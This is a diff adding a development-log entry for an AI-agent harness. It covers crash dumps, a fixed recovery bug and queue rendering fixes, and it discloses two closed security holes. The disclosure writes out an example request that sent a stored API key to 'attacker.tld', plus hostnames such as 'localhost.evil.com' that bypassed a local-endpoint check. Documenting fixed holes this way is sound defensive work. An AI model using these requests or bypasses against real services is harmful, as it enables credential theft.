@@ -5939,3 +5939,85 @@ boot functions are present, checked on the downloaded binary as well as the loca
 one. Assets verified three ways, 0 mismatches against each.
 
 Counts at release: 533 unit, 182 integration, 12 MCP.
+
+---
+
+## Round 4 / Wave 38 - the crash dump, two security holes, and a recovery that lost the task
+
+### The crash dump
+
+The operator reported a process that simply died - a model emitted a 5,000-token
+thinking block and then a large `write_file`, and nothing was said. A crash that
+leaves no artefact cannot be diagnosed.
+
+`src/crash_report.rs` installs a panic hook as early as `main` can place it in a
+real directory and writes `debug_[timestamp].txt` beside the db. It carries the
+version, the panic location and message, the thread name, the command line, the
+environment, a stack capture, and a STATE SNAPSHOT - the ring of the last forty
+things the harness was doing. That ring is instrumented at the three points an
+operator would ask "what was it": every model call, every tool execution with the
+argument size (the exact shape the reported crash had), and every compaction.
+
+What it deliberately does NOT claim: a panic hook runs only for a Rust panic. It
+does not run for a SIGSEGV, an abort, a stack overflow into a foreign frame, or an
+OS kill. Those need an exception filter and more FFI than it is worth, so the
+module says so and the dump file says so too.
+
+### Two security holes the audit found, both closed
+
+**`POST /api/providers/test` was a credential-dispatch primitive.** The key
+fallback matched a stored provider by the caller-supplied `provider_id` as well as
+by base. Any caller - and a credential-less loopback caller is LocalTrusted - could
+POST `{api_base:"https://attacker.tld/v1", provider_id:"openai", api_key:""}` and
+the harness would send `Authorization: Bearer <the stored key>` to attacker.tld.
+Provider ids are readable by any Viewer and `GET /api/providers` returns no key by
+design, so this was the only way to obtain one, and it handed it to an attacker's
+server. The id arm is gone; a stored key is attached only when the base matches.
+
+**`is_local_provider_endpoint` was a substring check.** `contains("localhost")`
+matched anywhere, so `https://localhost.evil.com/v1` and
+`https://evil.tld/v1#localhost` counted as local - and a local endpoint is exactly
+where the guard on a base-URL change does not require a fresh key. A stored
+credential could be repointed at an attacker's host and kept. The host is now
+parsed and compared exactly, failing closed. The tests caught a bug in my own fix:
+the list kept the brackets on `[::1]` while the parser strips them, so
+`http://[::1]:1234/v1` was not local.
+
+### Recovery on restart could not see the user's message
+
+The reported bug, and the mechanism is now precise.
+`begin_turn_with_command_and_attachments` pushed the user's prompt into
+`session.history` as a UI event only; the corresponding `ChatMessage::user` was
+built later inside the runner's own context and reached `session.llm_messages`
+only through the mid-turn checkpoint sink, which fires after the FIRST model
+round-trip. Meanwhile the `status = "running"` row that makes a session count as
+interrupted is persisted by the turn-start write - i.e. before that.
+
+So a restart inside that window left message rows with no user request in them.
+`ensure_session_loaded` hydrates the history (which has the user's event, UI-only)
+and the messages (which do not), never converting one into the other. The recovery
+turn was therefore built from a list that lacked the task, its synthetic prompt
+became the only user-role message, and `/continue` told the model to "re-read the
+last user request in the conversation above" - a message that was not there.
+
+The message is now pushed into `llm_messages` at turn start, at the source, so it
+is present for the runner and for a recovery alike.
+
+### The queue "double send"
+
+The audit's verdict: **the state in the screenshot is one message rendered in two
+places by design** - a transcript bubble and a control tray row, and the server
+enqueues exactly once per POST. Not a double send. Four real client-side defects
+were also found and fixed, all in the queue-id dataset lifecycle, and each of them
+could leave a ghost: the idle branch never stamped `data-queue-id`, so the tray's
+Remove/Steer acted on the wrong bubble; `PromptDequeued` de-badged by first-match
+rather than by id; `findQueuedBubble`'s fallback returned the first badged bubble
+for any queue; and the catch-all stripped `data-optimistic` without stamping a turn
+id, which made the real `UserMessage` append a SECOND bubble.
+
+### One operational lesson worth recording
+
+Six rounds of `cargo test` were burned on "Permission denied" writing the test
+binary. The cause was orphaned `cargo.exe` from earlier commands that the harness
+had moved to the background when their timeout expired - each one re-launching the
+test binary and re-taking the lock. Killing the cargo tree cleared it in one step.
